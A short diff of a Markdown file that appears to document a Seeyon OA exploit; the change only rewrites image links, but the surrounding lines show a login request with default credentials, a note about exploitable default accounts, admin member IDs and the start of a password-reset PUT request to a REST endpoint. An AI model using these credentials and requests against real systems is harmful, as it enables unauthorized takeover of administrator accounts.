@@ -13,7 +13,7 @@ Connection: close
 UserAgentFrom=xx&login_username=audit-admin&login_password=seeyon123456
 ```
 
-![[CleanShot2024-09-21at19.43.24@2x.png]]
+![](images/CleanShot2024-09-21at19.43.24@2x.png)
 
 >可利用的默认用户和密码
 
@@ -51,7 +51,7 @@ audit-admin -4401606663639775639
 group-admin 5725175934914479521
 ```
 
-![[CleanShot2024-09-21at19.45.16@2x.png]]
+![](images/CleanShot2024-09-21at19.45.16@2x.png)
 
 ```
 PUT /seeyon/rest/orgMember/-4401606663639775639/password/share.do HTTP/1.1
